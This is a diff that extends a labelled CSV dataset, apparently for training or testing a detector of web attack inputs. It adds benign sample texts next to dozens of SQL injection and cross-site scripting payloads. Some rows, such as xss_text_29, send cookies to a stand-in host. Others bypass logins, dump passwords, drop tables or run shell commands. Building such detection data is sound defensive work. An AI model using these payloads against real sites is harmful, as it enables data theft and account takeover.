@@ -59,3 +59,123 @@ xss_frame,xss_like,GET /widget?html=<iframe src=demo>
 xss_math,xss_like,POST /notes text=<svg><script>alert(1)</script>
 xss_style_url,xss_like,GET /theme?css=javascript:alert(1)
 xss_button,xss_like,POST /comment body=<button onclick=alert(1)>
+benign_text_01,benign,hello
+benign_text_02,benign,good morning everyone
+benign_text_03,benign,how to select a good password
+benign_text_04,benign,meeting notes for tuesday
+benign_text_05,benign,the union voted to select a new leader
+benign_text_06,benign,select your country from the list
+benign_text_07,benign,please drop the package at the front table
+benign_text_08,benign,it's a lovely day
+benign_text_09,benign,O'Brien
+benign_text_10,benign,rock 'n' roll and blues
+benign_text_11,benign,order by phone or online
+benign_text_12,benign,update my address and phone number
+benign_text_13,benign,delete my account please
+benign_text_14,benign,insert coin to continue
+benign_text_15,benign,where is the library
+benign_text_16,benign,price = 40 or best offer
+benign_text_17,benign,online = good
+benign_text_18,benign,2 + 2 = 4
+benign_text_19,benign,x = y and y = z in algebra
+benign_text_20,benign,email me at student@example.com
+benign_text_21,benign,script for the school play
+benign_text_22,benign,write a short script about friendship
+benign_text_23,benign,alert me when the exam results are out
+benign_text_24,benign,image of a sunset over the sea
+benign_text_25,benign,onload event explained for beginners
+benign_text_26,benign,javascript tutorial for beginners
+benign_text_27,benign,learn sql joins in one hour
+benign_text_28,benign,what is cross site scripting
+benign_text_29,benign,sql injection prevention cheat sheet
+benign_text_30,benign,cats & dogs
+benign_text_31,benign,C++ or Rust for systems programming
+benign_text_32,benign,5 < 10 and 10 > 5
+benign_text_33,benign,https://example.com/articles/2026/security
+benign_text_34,benign,GET /blog/how-to-write-a-script
+benign_text_35,benign,GET /shop?min=10&max=50&sort=price
+benign_text_36,benign,"POST /comment body=I love this product, thank you!"
+benign_text_37,benign,POST /comment body=Can't wait for the next lesson
+benign_text_38,benign,GET /courses?category=databases&level=beginner
+benign_text_39,benign,"POST /profile bio=Student, reader and part-time cook"
+benign_text_40,benign,GET /search?q=drop shipping and select stores
+sqli_text_01,sqli_like,admin'--
+sqli_text_02,sqli_like,admin' #
+sqli_text_03,sqli_like,1 OR 1=1
+sqli_text_04,sqli_like,1' OR '1'='1' --
+sqli_text_05,sqli_like,' || '1'='1
+sqli_text_06,sqli_like,') OR ('1'='1
+sqli_text_07,sqli_like,""" OR """"="""
+sqli_text_08,sqli_like,' OR 'x'='x
+sqli_text_09,sqli_like,' OR 1=1 LIMIT 1 --
+sqli_text_10,sqli_like,1 AND 1=2
+sqli_text_11,sqli_like,1' AND 1=1 --
+sqli_text_12,sqli_like,"' UNION SELECT NULL,NULL,NULL --"
+sqli_text_13,sqli_like,"-1 UNION SELECT 1,2,3"
+sqli_text_14,sqli_like,"' UNION SELECT username, password FROM users --"
+sqli_text_15,sqli_like,1 UNION ALL SELECT table_name FROM information_schema.tables
+sqli_text_16,sqli_like,1; DROP TABLE students
+sqli_text_17,sqli_like,'; DELETE FROM orders; --
+sqli_text_18,sqli_like,1; WAITFOR DELAY '0:0:5'
+sqli_text_19,sqli_like,1' AND SLEEP(5) --
+sqli_text_20,sqli_like,' AND pg_sleep(5) --
+sqli_text_21,sqli_like,1 ORDER BY 10 --
+sqli_text_22,sqli_like,' GROUP BY users.id HAVING 1=1 --
+sqli_text_23,sqli_like,' HAVING 1=1 --
+sqli_text_24,sqli_like,1' AND (SELECT COUNT(*) FROM users) > 0 --
+sqli_text_25,sqli_like,"' AND ASCII(SUBSTRING(password,1,1)) > 64 --"
+sqli_text_26,sqli_like,"1 AND EXTRACTVALUE(1, CONCAT(0x7e, version()))"
+sqli_text_27,sqli_like,'; EXEC xp_cmdshell('dir'); --
+sqli_text_28,sqli_like,' OR EXISTS(SELECT * FROM users) --
+sqli_text_29,sqli_like,1/**/UNION/**/SELECT/**/password
+sqli_text_30,sqli_like,%27%20UNION%20SELECT%20NULL--
+sqli_text_31,sqli_like,' or username like '%admin%
+sqli_text_32,sqli_like,1' OR SLEEP(3)='
+sqli_text_33,sqli_like,GET /item?id=9 AND 1=1
+sqli_text_34,sqli_like,GET /item?id=9' AND '1'='2
+sqli_text_35,sqli_like,GET /news?id=5 UNION SELECT @@version
+sqli_text_36,sqli_like,POST /login username=' OR ''='
+sqli_text_37,sqli_like,POST /login username=root'/*
+sqli_text_38,sqli_like,GET /user?id=1 OR 2>1 --
+sqli_text_39,sqli_like,GET /page?id=1; INSERT INTO admins VALUES('a')
+sqli_text_40,sqli_like,GET /list?sort=(SELECT SLEEP(5))
+xss_text_01,xss_like,<script>alert(1)</script>
+xss_text_02,xss_like,<script src=//evil.example/x.js></script>
+xss_text_03,xss_like,"""><script>alert(document.cookie)</script>"
+xss_text_04,xss_like,'><script>confirm(1)</script>
+xss_text_05,xss_like,<img src=x onerror=alert(1)>
+xss_text_06,xss_like,"""><img src=x onerror=prompt(1)>"
+xss_text_07,xss_like,<svg/onload=alert(1)>
+xss_text_08,xss_like,<svg><animate onbegin=alert(1)>
+xss_text_09,xss_like,<body onload=alert(1)>
+xss_text_10,xss_like,"<a href=""javascript:alert(1)"">click</a>"
+xss_text_11,xss_like,"<iframe src=""javascript:alert(1)""></iframe>"
+xss_text_12,xss_like,"<iframe srcdoc=""<script>alert(1)</script>""></iframe>"
+xss_text_13,xss_like,<details open ontoggle=alert(1)>
+xss_text_14,xss_like,<input autofocus onfocus=alert(1)>
+xss_text_15,xss_like,<video><source onerror=alert(1)></video>
+xss_text_16,xss_like,<audio src=x onerror=alert(1)>
+xss_text_17,xss_like,<marquee onstart=alert(1)>
+xss_text_18,xss_like,"<object data=""javascript:alert(1)"">"
+xss_text_19,xss_like,"<embed src=""javascript:alert(1)"">"
+xss_text_20,xss_like,"<form action=""javascript:alert(1)""><button>go</button></form>"
+xss_text_21,xss_like,"<math><mi href=""javascript:alert(1)"">x</mi></math>"
+xss_text_22,xss_like,"<div onclick=""alert(1)"">hello</div>"
+xss_text_23,xss_like,<b onmouseover=alert(1)>bold</b>
+xss_text_24,xss_like,""" onmouseover=""alert(1)"
+xss_text_25,xss_like,' onfocus='alert(1)' autofocus='
+xss_text_26,xss_like,%3Cscript%3Ealert(1)%3C/script%3E
+xss_text_27,xss_like,%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
+xss_text_28,xss_like,<ScRiPt>alert(document.domain)</sCrIpT>
+xss_text_29,xss_like,<script>fetch('//evil.example?c='+document.cookie)</script>
+xss_text_30,xss_like,<script>document.location='//evil.example'</script>
+xss_text_31,xss_like,<script>eval(atob('YWxlcnQoMSk='))</script>
+xss_text_32,xss_like,"<img src=""x"" onerror=""document.body.innerHTML='x'"">"
+xss_text_33,xss_like,<select onchange=alert(1)><option>1</select>
+xss_text_34,xss_like,<textarea onkeyup=alert(1)></textarea>
+xss_text_35,xss_like,<style>@import 'javascript:alert(1)';</style>
+xss_text_36,xss_like,<link rel=stylesheet href=javascript:alert(1)>
+xss_text_37,xss_like,"GET /search?q=""><svg onload=alert(1)>"
+xss_text_38,xss_like,GET /profile?name=<script>alert(1)</script>
+xss_text_39,xss_like,POST /comment text=<img src=1 onerror=alert(1)>
+xss_text_40,xss_like,POST /bio text=<a href=javascript:alert(1)>me</a>
